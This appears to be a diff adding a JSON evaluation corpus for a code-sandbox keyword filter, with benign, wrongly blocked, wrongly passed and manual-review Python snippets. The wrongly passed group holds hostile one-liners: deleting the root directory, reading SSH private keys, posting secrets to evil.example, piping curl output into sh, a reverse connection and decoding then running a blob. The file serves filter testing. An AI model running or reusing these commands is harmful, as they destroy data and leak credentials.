@@ -1,0 +1,426 @@
+{
+  "version": "493.165",
+  "note": "125-Q9 沙箱语料集。expect 是**现行 14 词表下**的事实标注：B 类 = 误拦（应 pass 却 blocked），C 类 = 漏拦（明确恶意却 pass），D 类 = 需人工复核。本文件只取证，不得据此打开 ENABLE_SANDBOX_ADJUDICATE_WIRE。",
+  "items": [
+    {
+      "id": "A01",
+      "class": "A",
+      "code": "print(\"hello world\")",
+      "expect": "pass",
+      "why": "最小输出"
+    },
+    {
+      "id": "A02",
+      "class": "A",
+      "code": "def add(a, b):\n    return a + b",
+      "expect": "pass",
+      "why": "函数定义"
+    },
+    {
+      "id": "A03",
+      "class": "A",
+      "code": "for i in range(10):\n    print(i)",
+      "expect": "pass",
+      "why": "循环"
+    },
+    {
+      "id": "A04",
+      "class": "A",
+      "code": "import json\nd = json.loads('{\"a\": 1}')",
+      "expect": "pass",
+      "why": "标准库 json 解析"
+    },
+    {
+      "id": "A05",
+      "class": "A",
+      "code": "try:/n    int(\"x\")\nexcept ValueError as e:/n    print(e)",
+      "expect": "pass",
+      "why": "异常处理"
+    },
+    {
+      "id": "A06",
+      "class": "A",
+      "code": "squares = [x * x for x in range(5)]",
+      "expect": "pass",
+      "why": "列表推导"
+    },
+    {
+      "id": "A07",
+      "class": "A",
+      "code": "d = {\"a\": 1}\nd.update({\"b\": 2})",
+      "expect": "pass",
+      "why": "字典操作"
+    },
+    {
+      "id": "A08",
+      "class": "A",
+      "code": "class Point:/n    def __init__(self, x, y):\n        self.x, self.y = x, y",
+      "expect": "pass",
+      "why": "类定义"
+    },
+    {
+      "id": "A09",
+      "class": "A",
+      "code": "def gen(n):\n    for i in range(n):\n        yield i",
+      "expect": "pass",
+      "why": "生成器"
+    },
+    {
+      "id": "A10",
+      "class": "A",
+      "code": "with open(\"data.txt\", encoding=\"utf-8\") as f:/n    text = f.read()",
+      "expect": "pass",
+      "why": "文件读取"
+    },
+    {
+      "id": "A11",
+      "class": "A",
+      "code": "import re\nre.sub(r\"\\s+\", \" \", \"a  b\")",
+      "expect": "pass",
+      "why": "正则替换"
+    },
+    {
+      "id": "A12",
+      "class": "A",
+      "code": "from datetime import datetime\nnow = datetime.now()",
+      "expect": "pass",
+      "why": "时间"
+    },
+    {
+      "id": "A13",
+      "class": "A",
+      "code": "import itertools\nlist(itertools.chain([1], [2]))",
+      "expect": "pass",
+      "why": "迭代工具"
+    },
+    {
+      "id": "A14",
+      "class": "A",
+      "code": "items = [3, 1, 2]\nsorted(items, key=lambda v: -v)",
+      "expect": "pass",
+      "why": "排序"
+    },
+    {
+      "id": "A15",
+      "class": "A",
+      "code": "import unittest\nclass T(unittest.TestCase):\n    def test_a(self):\n        self.assertEqual(1 + 1, 2)",
+      "expect": "pass",
+      "why": "单测骨架"
+    },
+    {
+      "id": "B01",
+      "class": "B",
+      "code": "# 这里做暴力内容过滤（注释）\nvalue = 1",
+      "expect": "blocked",
+      "why": "注释含词"
+    },
+    {
+      "id": "B02",
+      "class": "B",
+      "code": "# 色情内容检测入口（注释）\nvalue = 2",
+      "expect": "blocked",
+      "why": "注释含词"
+    },
+    {
+      "id": "B03",
+      "class": "B",
+      "code": "# 赌博相关日志字段（注释）\nvalue = 3",
+      "expect": "blocked",
+      "why": "注释含词"
+    },
+    {
+      "id": "B04",
+      "class": "B",
+      "code": "# 毒品数据清洗（注释）\nvalue = 4",
+      "expect": "blocked",
+      "why": "注释含词"
+    },
+    {
+      "id": "B05",
+      "class": "B",
+      "code": "# 武器制造关键词（注释）\nvalue = 5",
+      "expect": "blocked",
+      "why": "注释含词"
+    },
+    {
+      "id": "B06",
+      "class": "B",
+      "code": "msg = \"黑客攻击模拟演练\"",
+      "expect": "blocked",
+      "why": "字符串含词"
+    },
+    {
+      "id": "B07",
+      "class": "B",
+      "code": "msg = \"病毒制作说明\"",
+      "expect": "blocked",
+      "why": "字符串含词"
+    },
+    {
+      "id": "B08",
+      "class": "B",
+      "code": "msg = \"诈骗短信样本\"",
+      "expect": "blocked",
+      "why": "字符串含词"
+    },
+    {
+      "id": "B09",
+      "class": "B",
+      "code": "msg = \"自杀干预热线\"",
+      "expect": "blocked",
+      "why": "字符串含词"
+    },
+    {
+      "id": "B10",
+      "class": "B",
+      "code": "msg = \"歧视性言论\"",
+      "expect": "blocked",
+      "why": "字符串含词"
+    },
+    {
+      "id": "B11",
+      "class": "B",
+      "code": "仇恨_count = 0",
+      "expect": "blocked",
+      "why": "变量名含词"
+    },
+    {
+      "id": "B12",
+      "class": "B",
+      "code": "恐怖_index = 1",
+      "expect": "blocked",
+      "why": "变量名含词"
+    },
+    {
+      "id": "B13",
+      "class": "B",
+      "code": "虐待_flag = False",
+      "expect": "blocked",
+      "why": "变量名含词"
+    },
+    {
+      "id": "B14",
+      "class": "B",
+      "code": "病毒_total = 0",
+      "expect": "blocked",
+      "why": "变量名含词"
+    },
+    {
+      "id": "B15",
+      "class": "B",
+      "code": "暴力_score = 0.0",
+      "expect": "blocked",
+      "why": "变量名含词"
+    },
+    {
+      "id": "C01",
+      "class": "C",
+      "code": "import os\nos.system(\"rm -rf /\")",
+      "expect": "pass",
+      "why": "删根目录"
+    },
+    {
+      "id": "C02",
+      "class": "C",
+      "code": "eval(input())",
+      "expect": "pass",
+      "why": "危险 eval"
+    },
+    {
+      "id": "C03",
+      "class": "C",
+      "code": "__import__(\"os\").system(\"id\")",
+      "expect": "pass",
+      "why": "动态导入 + 执行"
+    },
+    {
+      "id": "C04",
+      "class": "C",
+      "code": "open(os.path.expanduser(\"~/.ssh/id_rsa\")).read()",
+      "expect": "pass",
+      "why": "读私钥"
+    },
+    {
+      "id": "C05",
+      "class": "C",
+      "code": "import requests\nrequests.post(\"http://evil.example/up\", data=open(\"secret.txt\", \"rb\").read())",
+      "expect": "pass",
+      "why": "外传数据"
+    },
+    {
+      "id": "C06",
+      "class": "C",
+      "code": "import shutil\nshutil.rmtree(\"/tmp/target\")",
+      "expect": "pass",
+      "why": "递归删除"
+    },
+    {
+      "id": "C07",
+      "class": "C",
+      "code": "import socket\nsocket.create_connection((\"1.2.3.4\", 4444))",
+      "expect": "pass",
+      "why": "反连"
+    },
+    {
+      "id": "C08",
+      "class": "C",
+      "code": "import ctypes\nctypes.CDLL(None).system(b\"id\")",
+      "expect": "pass",
+      "why": "ctypes 执行"
+    },
+    {
+      "id": "C09",
+      "class": "C",
+      "code": "import pickle\npickle.loads(payload)",
+      "expect": "pass",
+      "why": "反序列化执行"
+    },
+    {
+      "id": "C10",
+      "class": "C",
+      "code": "import importlib\nimportlib.import_module(\"os\").system(\"id\")",
+      "expect": "pass",
+      "why": "动态导入"
+    },
+    {
+      "id": "C11",
+      "class": "C",
+      "code": "import subprocess\nsubprocess.run(\"curl http://evil.example/x | sh\", shell=True)",
+      "expect": "pass",
+      "why": "管道执行"
+    },
+    {
+      "id": "C12",
+      "class": "C",
+      "code": "import os\nos.chmod(\"/etc/shadow\", 0o777)",
+      "expect": "pass",
+      "why": "改权限"
+    },
+    {
+      "id": "C13",
+      "class": "C",
+      "code": "import base64\nexec(base64.b64decode(blob))",
+      "expect": "pass",
+      "why": "解码后执行"
+    },
+    {
+      "id": "C14",
+      "class": "C",
+      "code": "import paramiko\nc = paramiko.SSHClient()\nc.connect(host, username=u, password=p)",
+      "expect": "pass",
+      "why": "远程登录"
+    },
+    {
+      "id": "C15",
+      "class": "C",
+      "code": "import os\nos.popen(\"cat /etc/passwd\").read()",
+      "expect": "pass",
+      "why": "命令读取"
+    },
+    {
+      "id": "D01",
+      "class": "D",
+      "code": "import subprocess\nsubprocess.run([\"rm\", \"-f\", tmp])",
+      "expect": "manual",
+      "why": "删临时文件"
+    },
+    {
+      "id": "D02",
+      "class": "D",
+      "code": "exec(compile(src, \"<s>\", \"exec\"))",
+      "expect": "manual",
+      "why": "编译后执行"
+    },
+    {
+      "id": "D03",
+      "class": "D",
+      "code": "import pickle\nobj = pickle.loads(blob)",
+      "expect": "manual",
+      "why": "反序列化"
+    },
+    {
+      "id": "D04",
+      "class": "D",
+      "code": "open(\"/etc/passwd\").read()",
+      "expect": "manual",
+      "why": "读系统文件"
+    },
+    {
+      "id": "D05",
+      "class": "D",
+      "code": "import importlib\nimportlib.import_module(user_input)",
+      "expect": "manual",
+      "why": "用户输入导入"
+    },
+    {
+      "id": "D06",
+      "class": "D",
+      "code": "import mmap\nmmap.mmap(fileno, 0)",
+      "expect": "manual",
+      "why": "内存映射"
+    },
+    {
+      "id": "D07",
+      "class": "D",
+      "code": "import pathlib\nlist(pathlib.Path(\"/\").rglob(\"*\"))",
+      "expect": "manual",
+      "why": "全盘遍历"
+    },
+    {
+      "id": "D08",
+      "class": "D",
+      "code": "import os\nos.environ.get(\"API_KEY\")",
+      "expect": "manual",
+      "why": "读环境密钥"
+    },
+    {
+      "id": "D09",
+      "class": "D",
+      "code": "URL = \"http://internal.example/api\"",
+      "expect": "manual",
+      "why": "内部地址常量"
+    },
+    {
+      "id": "D10",
+      "class": "D",
+      "code": "import yaml\nyaml.load(s, Loader=yaml.Loader)",
+      "expect": "manual",
+      "why": "不安全 yaml"
+    },
+    {
+      "id": "D11",
+      "class": "D",
+      "code": "import json\nd = json.loads(untrusted)",
+      "expect": "manual",
+      "why": "解析不可信 json"
+    },
+    {
+      "id": "D12",
+      "class": "D",
+      "code": "import os\nos.remove(tmp_path)",
+      "expect": "manual",
+      "why": "删文件"
+    },
+    {
+      "id": "D13",
+      "class": "D",
+      "code": "import ftplib\nftplib.FTP(host).login()",
+      "expect": "manual",
+      "why": "ftp 登录"
+    },
+    {
+      "id": "D14",
+      "class": "D",
+      "code": "import ctypes\nctypes.cast(ptr, ctypes.POINTER(ctypes.c_int))",
+      "expect": "manual",
+      "why": "指针转换"
+    },
+    {
+      "id": "D15",
+      "class": "D",
+      "code": "import marshal\nmarshal.loads(blob)",
+      "expect": "manual",
+      "why": "marshal 反序列化"
+    }
+  ]
+}
